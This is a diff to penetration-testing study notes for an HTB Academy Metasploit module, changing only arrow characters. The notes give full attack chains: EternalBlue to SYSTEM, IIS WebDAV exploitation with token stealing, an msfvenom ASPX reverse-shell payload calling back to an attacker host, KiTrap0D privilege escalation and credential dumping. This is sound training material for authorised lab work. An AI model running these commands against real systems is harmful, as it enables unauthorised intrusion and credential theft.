@@ -4,7 +4,7 @@ description: "CPTS field notes for HTB Academy module 09, Using the Metasploit F
 ---
 
 ## Overview
-Metasploit Framework (MSF) end-to-end: msfconsole's architecture and module system, how to search/select/configure/run modules (exploits, auxiliary, post), payload theory (singles/stagers/stages, encoders), the built-in PostgreSQL database and workspaces, plugins/mixins, session and job management, Meterpreter as the core post-exploitation agent, msfvenom for standalone payload generation, and a high-level look at AV/IDS/IPS evasion. Full walkthroughs covered: EternalBlue (MS17-010) to a SYSTEM Meterpreter shell, an IIS6 WebDAV upload RCE with manual token-stealing + local exploit suggester + privesc, and an FTP-anonymous-upload → ASPX reverse shell → KiTrap0D privesc chain.
+Metasploit Framework (MSF) end-to-end: msfconsole's architecture and module system, how to search/select/configure/run modules (exploits, auxiliary, post), payload theory (singles/stagers/stages, encoders), the built-in PostgreSQL database and workspaces, plugins/mixins, session and job management, Meterpreter as the core post-exploitation agent, msfvenom for standalone payload generation, and a high-level look at AV/IDS/IPS evasion. Full walkthroughs covered: EternalBlue (MS17-010) to a SYSTEM Meterpreter shell, an IIS6 WebDAV upload RCE with manual token-stealing + local exploit suggester + privesc, and an FTP-anonymous-upload -> ASPX reverse shell -> KiTrap0D privesc chain.
 
 ## Key Concepts
 
@@ -18,7 +18,7 @@ Metasploit Pro (commercial, GUI, team collab, built-in reporting) vs. Framework 
 Default root: `/usr/share/metasploit-framework/`. Key subfolders: `data`, `documentation`, `lib`, `modules` (split into `auxiliary/`, `encoders/`, `evasion/`, `exploits/`, `nops/`, `payloads/`, `post/`), `plugins/`, `scripts/`, `tools/`. User overrides/home-folder mirror lives at `~/.msf4/` (history, local, logos, logs, loot, modules, plugins, store).
 
 ### MSF Engagement Structure (5 phases)
-Enumeration → Preparation → Exploitation → Privilege Escalation → Post-Exploitation. Maps module types to phases naturally (auxiliary for enum, exploits+payloads for exploitation, post for privesc/post-ex).
+Enumeration -> Preparation -> Exploitation -> Privilege Escalation -> Post-Exploitation. Maps module types to phases naturally (auxiliary for enum, exploits+payloads for exploitation, post for privesc/post-ex).
 
 ### Module types & path syntax
 Path format: `<index> <type>/<os>/<service>/<name>`.
@@ -44,7 +44,7 @@ Only **Auxiliary**, **Exploits**, and **Post** are initiators you `use` directly
 - **Stagers**: small, reliable first-stage code; NX vs NO-NX distinction affects which stager variant MSF auto-selects.
 - **Stages**: downloaded by the stager after it connects; this is where Meterpreter/VNC Injection payloads live. For very large stages, a "middle stager" can be used.
 - Stage0/Stage1 concept: Stage0 = compact initial shellcode that just opens the connection (small footprint aids AV/IPS evasion); Stage1 = the larger functional payload delivered once the connection is up.
-- Reverse connections (target → attacker) are generally favored over bind because most firewalls trust outbound traffic more than unsolicited inbound.
+- Reverse connections (target -> attacker) are generally favored over bind because most firewalls trust outbound traffic more than unsolicited inbound.
 
 ### Meterpreter payload
 DLL-injection-based, memory-resident (no disk artifacts), dynamically loads extensions (e.g. GentilKiwi's Mimikatz/Kiwi plugin) over the wire. Design goals: **Stealthy** (in-memory, process migration, no new process), **Powerful** (channelized comms let you spawn a full shell *inside* Meterpreter over the same encrypted channel), **Extensible** (load new features at runtime without rebuilding).
@@ -54,14 +54,14 @@ Historical role: make payloads processor/arch-compatible (x64/x86/sparc/ppc/mips
 
 ### Databases
 msfconsole has native PostgreSQL integration for persisting scan/host/service/credential/loot data across a session or engagement.
-- Setup: `sudo systemctl start postgresql` → `sudo msfdb init` → `msfconsole` or `sudo msfdb run` (auto-connects). `msfdb status` / `msfdb reinit` for troubleshooting (common Bundler/rake error after Metasploit updates, fix by `apt update` then retry init).
+- Setup: `sudo systemctl start postgresql` -> `sudo msfdb init` -> `msfconsole` or `sudo msfdb run` (auto-connects). `msfdb status` / `msfdb reinit` for troubleshooting (common Bundler/rake error after Metasploit updates, fix by `apt update` then retry init).
 - **Workspaces**: think "folders" to segregate hosts/results by engagement, subnet, or client (`workspace`, `workspace -a <name>`, `workspace <name>` to switch, `workspace -d`, `workspace -D` delete all, `workspace -r` rename).
 - Import/export: `db_import <file>.xml` (Nmap XML preferred format), `db_export -f xml|pwdump <file>`.
 - `db_nmap <flags> <target>` runs Nmap directly inside msfconsole and auto-populates `hosts`/`services`.
 - Data tables: `hosts`, `services`, `creds` (full add/filter syntax incl. NTLM/SSH-key/JtR-hash-type support), `loot` (hash dumps, passwd/shadow files, etc.): each has rich filter flags (`-a` add, `-d` delete, `-c` columns, `-S`/`-s` search, `-o` export to CSV).
 
 ### Plugins & Mixins
-- Plugins are third-party software integrated into msfconsole (Nessus, OpenVAS, NexPose, sqlmap, Mimikatz v1, Incognito, etc.), stored in `/usr/share/metasploit-framework/plugins/`. Load with `load <name>`; each adds its own command set (e.g. `load nessus` → `nessus_help`, `nessus_connect`, `nessus_policy_list`...). New community plugins are copied as `.rb` files into that same folder.
+- Plugins are third-party software integrated into msfconsole (Nessus, OpenVAS, NexPose, sqlmap, Mimikatz v1, Incognito, etc.), stored in `/usr/share/metasploit-framework/plugins/`. Load with `load <name>`; each adds its own command set (e.g. `load nessus` -> `nessus_help`, `nessus_connect`, `nessus_policy_list`...). New community plugins are copied as `.rb` files into that same folder.
 - Mixins are Ruby's version of multiple-inheritance-via-inclusion (`include ModuleName`): used to add optional features to many classes, or one feature to many classes, without true inheritance. Not something a beginner needs to touch directly, but explains MSF's internal flexibility/complexity.
 
 ### Sessions & Jobs
@@ -251,17 +251,17 @@ reload_all                                                # rescan for newly add
 
 ## Exploitation / Technique Walkthrough
 
-### EternalBlue (MS17-010) → Meterpreter → SYSTEM
-`search eternalblue` / `use 0` → `set RHOSTS` / `setg RHOSTS`, `setg LHOST` → `show payloads` → `grep meterpreter show payloads` → `set payload windows/x64/meterpreter/reverse_tcp` → `ifconfig` (confirm LHOST) → `run` → lands a Meterpreter session directly as `NT AUTHORITY\SYSTEM` (`getuid`, not `whoami`).
+### EternalBlue (MS17-010) -> Meterpreter -> SYSTEM
+`search eternalblue` / `use 0` -> `set RHOSTS` / `setg RHOSTS`, `setg LHOST` -> `show payloads` -> `grep meterpreter show payloads` -> `set payload windows/x64/meterpreter/reverse_tcp` -> `ifconfig` (confirm LHOST) -> `run` -> lands a Meterpreter session directly as `NT AUTHORITY\SYSTEM` (`getuid`, not `whoami`).
 
 ### IIS 6.0 WebDAV upload RCE (CVE-2017-7269) + manual privesc
-`db_nmap -sV -p- -T5 -A <target>` finds IIS 6.0 → `search iis_webdav_upload_asp` → `use 0` → `set RHOST`/`set LHOST tun0` → `run` → Meterpreter lands but `getuid` fails (access denied) → `ps` to find a higher-priv process (e.g. `wmiprvse.exe` running as `NT AUTHORITY\NETWORK SERVICE`) → `steal_token <pid>` → `getuid` confirms new context → explore filesystem, hit an access-denied folder → `bg` the session → `search local_exploit_suggester` → `use` it, `set SESSION <id>` → `run` → pick a suggested local exploit (e.g. `ms15_051_client_copy_image`) → `set session`, `set LHOST`, `run` → new Meterpreter session as `NT AUTHORITY\SYSTEM` → `hashdump`, `lsa_dump_sam`, `lsa_dump_secrets` to harvest credential material for further pivoting.
+`db_nmap -sV -p- -T5 -A <target>` finds IIS 6.0 -> `search iis_webdav_upload_asp` -> `use 0` -> `set RHOST`/`set LHOST tun0` -> `run` -> Meterpreter lands but `getuid` fails (access denied) -> `ps` to find a higher-priv process (e.g. `wmiprvse.exe` running as `NT AUTHORITY\NETWORK SERVICE`) -> `steal_token <pid>` -> `getuid` confirms new context -> explore filesystem, hit an access-denied folder -> `bg` the session -> `search local_exploit_suggester` -> `use` it, `set SESSION <id>` -> `run` -> pick a suggested local exploit (e.g. `ms15_051_client_copy_image`) -> `set session`, `set LHOST`, `run` -> new Meterpreter session as `NT AUTHORITY\SYSTEM` -> `hashdump`, `lsa_dump_sam`, `lsa_dump_secrets` to harvest credential material for further pivoting.
 
-### FTP-anonymous-upload → ASPX reverse shell → KiTrap0D privesc
-`nmap` finds anonymous FTP + IIS 7.5 web root serving the same `/uploads` directory → generate `msfvenom -p windows/meterpreter/reverse_tcp LHOST=... LPORT=... -f aspx > reverse_shell.aspx` → FTP `put reverse_shell.aspx` → set up `use multi/handler`, `set LHOST/LPORT`, `run` → browse to the uploaded `.aspx` URL to trigger it → session lands as `IIS APPPOOL\Web` (low-priv) → `search local exploit suggester` → run it against the session → multiple candidates returned → `use exploit/windows/local/ms10_015_kitrap0d`, `set SESSION`, `set LPORT`, `run` → new session as `NT AUTHORITY\SYSTEM`.
+### FTP-anonymous-upload -> ASPX reverse shell -> KiTrap0D privesc
+`nmap` finds anonymous FTP + IIS 7.5 web root serving the same `/uploads` directory -> generate `msfvenom -p windows/meterpreter/reverse_tcp LHOST=... LPORT=... -f aspx > reverse_shell.aspx` -> FTP `put reverse_shell.aspx` -> set up `use multi/handler`, `set LHOST/LPORT`, `run` -> browse to the uploaded `.aspx` URL to trigger it -> session lands as `IIS APPPOOL\Web` (low-priv) -> `search local exploit suggester` -> run it against the session -> multiple candidates returned -> `use exploit/windows/local/ms10_015_kitrap0d`, `set SESSION`, `set LPORT`, `run` -> new session as `NT AUTHORITY\SYSTEM`.
 
 ### Nagios3 / Bludit: porting a non-default module
-Not in official MSF repo → `searchsploit nagios3` / `searchsploit -t Nagios3 --exclude=".py"` finds a `.rb` PoC on ExploitDB → copy into the right `modules/exploits/<os>/<service>/` subfolder with a proper snake_case filename → `reload_all` or restart msfconsole with `-m <path>` → `use` it like any built-in module. For a fully custom port (e.g. Bludit auth bruteforce bypass), reuse an existing similar module as Ruby boilerplate, adjust the `include` mixins (`Msf::Exploit::Remote::HttpClient`, `Msf::Exploit::PhpEXE`, `Msf::Auxiliary::Report`, dropping ones not needed like `FileDropper`), fill in `Name`/`Description`/`References`/`Targets`/`register_options`, then write the actual exploit logic in Ruby.
+Not in official MSF repo -> `searchsploit nagios3` / `searchsploit -t Nagios3 --exclude=".py"` finds a `.rb` PoC on ExploitDB -> copy into the right `modules/exploits/<os>/<service>/` subfolder with a proper snake_case filename -> `reload_all` or restart msfconsole with `-m <path>` -> `use` it like any built-in module. For a fully custom port (e.g. Bludit auth bruteforce bypass), reuse an existing similar module as Ruby boilerplate, adjust the `include` mixins (`Msf::Exploit::Remote::HttpClient`, `Msf::Exploit::PhpEXE`, `Msf::Auxiliary::Report`, dropping ones not needed like `FileDropper`), fill in `Name`/`Description`/`References`/`Targets`/`register_options`, then write the actual exploit logic in Ruby.
 
 ## Privilege Escalation Notes
 - `post/multi/recon/local_exploit_suggester` automates checking a session against dozens of known local Windows privesc modules: results aren't 100% reliable (some report "service running, could not be validated" vs. "target appears vulnerable"); expect to try several candidates.
@@ -269,7 +269,7 @@ Not in official MSF repo → `searchsploit nagios3` / `searchsploit -t Nagios3 -
 - Still cross-reference with manual techniques in **Windows Privilege Escalation** (26): automated tools can miss paths or get flagged by EDR.
 
 ## Cheat Sheet / Quick Reference
-- Core loop for any module type: `search` → `use` → `show options` → `set RHOSTS/LHOST/...` → `check` (if supported) → `set payload` → `run`/`exploit`.
+- Core loop for any module type: `search` -> `use` -> `show options` -> `set RHOSTS/LHOST/...` -> `check` (if supported) -> `set payload` -> `run`/`exploit`.
 - `grep <term> show payloads` (and chainable `grep`) filters any msfconsole listing output.
 - `db_nmap` + workspaces keep an entire engagement's hosts/services/creds queryable from inside msfconsole.
 - `sessions -i <id>` / `bg` / `jobs -l` / `jobs -K`: sessions are live channels, jobs are backgrounded tasks; know the difference when a port needs freeing.
